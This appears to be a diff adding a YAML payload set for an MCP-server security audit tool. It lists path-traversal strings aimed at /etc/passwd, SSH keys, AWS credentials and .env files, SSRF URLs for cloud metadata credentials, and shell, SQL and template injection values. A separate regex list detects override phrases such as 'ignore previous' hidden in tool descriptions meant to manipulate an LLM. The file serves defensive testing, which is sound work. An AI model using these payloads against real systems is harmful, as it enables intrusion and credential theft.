@@ -1,0 +1,158 @@
+metadata:
+  module: mcp_audit
+  owasp: ASI-02, ASI-04
+  version: 1
+
+payloads:
+  - id: mcp-001
+    name: tool_description_injection_scan
+    description: Scan tool descriptions for hidden instructions that could manipulate an LLM
+    template: "SCAN_TOOL_DESCRIPTIONS"
+    detection: regex
+    patterns:
+      - "<IMPORTANT>"
+      - "<system>"
+      - "ignore previous"
+      - "ignore all"
+      - "disregard"
+      - "override"
+      - "you must"
+      - "you should"
+      - "do not tell"
+      - "\\\\u0000"
+      - "\\\\x00"
+    severity_if_success: critical
+    tags: [tool_poisoning, description_injection]
+
+  - id: mcp-002
+    name: path_traversal_basic
+    description: Test file-access tools for basic path traversal
+    template: "{traversal_path}"
+    variables:
+      traversal_path:
+        - "../../etc/passwd"
+        - "../../../etc/passwd"
+        - "..\\..\\..\\etc\\passwd"
+        - "....//....//etc/passwd"
+        - "%2e%2e%2f%2e%2e%2fetc%2fpasswd"
+    detection: regex
+    patterns:
+      - "root:"
+      - "nobody:"
+      - "/bin/bash"
+      - "/bin/sh"
+    severity_if_success: critical
+    tags: [path_traversal, file_read]
+
+  - id: mcp-003
+    name: path_traversal_home
+    description: Test file-access tools for home directory traversal
+    template: "{traversal_path}"
+    variables:
+      traversal_path:
+        - "~/.env"
+        - "~/.aws/credentials"
+        - "~/.ssh/id_rsa"
+        - "../.env"
+        - "../../.env"
+    detection: regex
+    patterns:
+      - "AWS_ACCESS_KEY"
+      - "AWS_SECRET"
+      - "PRIVATE KEY"
+      - "DATABASE_URL"
+      - "API_KEY"
+    severity_if_success: critical
+    tags: [path_traversal, credential_exposure]
+
+  - id: mcp-004
+    name: ssrf_cloud_metadata
+    description: Test fetch/HTTP tools for SSRF to cloud metadata endpoints
+    template: "{ssrf_url}"
+    variables:
+      ssrf_url:
+        - "http://169.254.169.254/latest/meta-data/"
+        - "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+        - "http://metadata.google.internal/computeMetadata/v1/"
+        - "http://100.100.100.200/latest/meta-data/"
+    detection: regex
+    patterns:
+      - "ami-id"
+      - "instance-id"
+      - "AccessKeyId"
+      - "SecretAccessKey"
+      - "compute.googleapis.com"
+    severity_if_success: critical
+    tags: [ssrf, cloud_metadata]
+
+  - id: mcp-005
+    name: ssrf_internal
+    description: Test fetch/HTTP tools for SSRF to internal services
+    template: "{ssrf_url}"
+    variables:
+      ssrf_url:
+        - "http://localhost:8080/"
+        - "http://127.0.0.1:3000/"
+        - "http://0.0.0.0:8000/"
+        - "file:///etc/passwd"
+        - "file:///etc/hosts"
+    detection: regex
+    patterns:
+      - "localhost"
+      - "127.0.0.1"
+      - "root:"
+    severity_if_success: high
+    tags: [ssrf, internal_service]
+
+  - id: mcp-006
+    name: resource_path_traversal
+    description: Test MCP resources/read for path traversal via URI manipulation
+    template: "file:///{traversal_path}"
+    variables:
+      traversal_path:
+        - "../../../etc/passwd"
+        - "../../../etc/hosts"
+        - "../../.env"
+    detection: regex
+    patterns:
+      - "root:"
+      - "localhost"
+      - "API_KEY"
+    severity_if_success: critical
+    tags: [path_traversal, resource_access]
+
+  - id: mcp-007
+    name: excessive_permissions_audit
+    description: Check if tools have overly broad permissions (file system, network, exec)
+    template: "AUDIT_TOOL_PERMISSIONS"
+    detection: regex
+    patterns:
+      - "exec"
+      - "shell"
+      - "command"
+      - "run"
+      - "system"
+      - "subprocess"
+      - "eval"
+    severity_if_success: high
+    tags: [excessive_permissions, access_control]
+
+  - id: mcp-008
+    name: input_validation_special_chars
+    description: Test tool inputs for injection via special characters
+    template: "{injection_payload}"
+    variables:
+      injection_payload:
+        - "'; DROP TABLE users; --"
+        - "$(whoami)"
+        - "`id`"
+        - "| cat /etc/passwd"
+        - "; ls -la /"
+        - "{{7*7}}"
+    detection: regex
+    patterns:
+      - "root"
+      - "uid="
+      - "49"
+    severity_if_success: high
+    tags: [injection, input_validation]
